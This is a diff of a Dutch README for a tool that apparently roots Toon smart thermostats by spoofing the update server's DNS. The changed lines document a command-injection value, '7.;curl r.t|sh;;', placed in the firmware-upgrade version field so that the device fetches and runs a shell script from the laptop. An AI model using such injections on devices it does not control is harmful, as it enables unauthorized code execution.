@@ -54,7 +54,7 @@ python -B toon_root_windows.py
 ## Hoe gebruik je het?
 
 ### Stap 1 — Controleer je laptop
-1. Kies bovenaan het IPv4-adres van de netwerkkaart waarmee je straks op hetzelfde netwerk zit als de Toon. De standaard Payload-poort is `80` (kortste `curl <ip>|sh`-injectie zonder `:poort`, met automatische fallback naar `31080` als poort `80` bezet is); **Upstream DNS** mag geen `127.0.0.1` of je eigen laptop-IP zijn (om een DNS-lus te voorkomen).
+1. Kies bovenaan het IPv4-adres van de netwerkkaart waarmee je straks op hetzelfde netwerk zit als de Toon. De standaard Payload-poort is `80` en het `<Ver>`-veld gebruikt de korte 16-teken hostnaam `r.t` (`7.;curl r.t|sh;;`, exact even kort als `1.1`), die onze DNS-server automatisch omzet naar jouw laptop-IP; met een los vinkje kun je optioneel overschakelen naar `1.1` (`1.0.0.1`, alleen zinvol als jouw router/hotspot `1.0.0.1` naar de laptop routeert). **Upstream DNS** mag geen `127.0.0.1` of je eigen laptop-IP zijn (om een DNS-lus te voorkomen).
 2. Kijk de checklist na. Onderaan staan directe knoppen om **Windows Firewall Openzetten** uit te voeren of via **DNS & Poort Hulp** te zien wat poort `53` bezet houdt. Ook bij het starten van de servers controleert de tool nogmaals je firewallregels en kan hij ze via UAC direct voor je toevoegen.
 
 ### Stap 2 — Stel je Wi-Fi / DNS in
@@ -87,7 +87,7 @@ Kies bovenaan één van de twee opties:
   - **Toon 2 (`nxt`) op `5.xx.100` (of blokkerende `5.x`):** zet de Toon 2 terug naar de ingebouwde recovery-firmware (`4.9.x`): houd de resetknop onderaan het scherm ingedrukt tijdens het opstarten, tik zodra het recovery-scherm verschijnt op het scherm, en blijf de resetknop vasthouden tot de melding komt dat de Toon over 3 seconden opnieuw opstart.
   - **Toon 1 (`qb2`) op blokkerende firmware:** Toon 1 heeft geen `4.9.x` recovery-knop; als de injectie op `qb2` geblokkeerd wordt, is een alternatieve rootmethode zoals `ToonRooter` / SD-kaart nodig.
 - **Wel DNS-verzoek (`feed.hae.int`) / `GetUpgrade`, maar Toon haalt payload niet op of meldt *Service center niet bereikbaar*:**
-  - Gebruik op Tab 1 standaard Payload-poort `80` (geeft de kortste injectie `7.;curl <ip>|sh;;` net als `root-toon.sh`) of probeer `31080` als een router/firewall poort `80` blokkeert.
+  - Gebruik op Tab 1 standaard Payload-poort `80` met de korte 16-teken host `r.t` (`7.;curl r.t|sh;;`) zodat de GetUpgrade-buffer nooit volloopt. Heb je op een hotspot/router expliciet een route voor `1.0.0.1` naar je laptop, dan kun je het vinkje `Korte injectie 1.1` proberen. Poort `31080` is alleen een fallback als iets op Windows poort `80` bezet houdt.
   - Gebruik je een travelrouter zoals een **GL.iNet Opal**: zet **DNS Rebinding Protection** UIT (*Network -> DNS*, anders blokkeert de router `feed.hae.int -> lokaal IP`), zet **AP / Client Isolation** UIT (geen Guest Wi-Fi), en haal tijdelijk **WAN / internet** los (of blokkeer `TCP/443` en `TCP/8883`) totdat de payload is binnengehaald.
   - Maakt de Toon na meerdere pogingen helemaal geen contact meer? Haal de Toon **10 seconden van de stroom**, controleer of het **Laptop-IP** op Tab 1 en in de router-DNS nog gelijk zijn, en test desnoods `http://<Laptop-IP>/payload.sh` op een telefoon op hetzelfde Wi-Fi.
 - **Poort 53 (`UDP/53`) al in gebruik op Windows:**
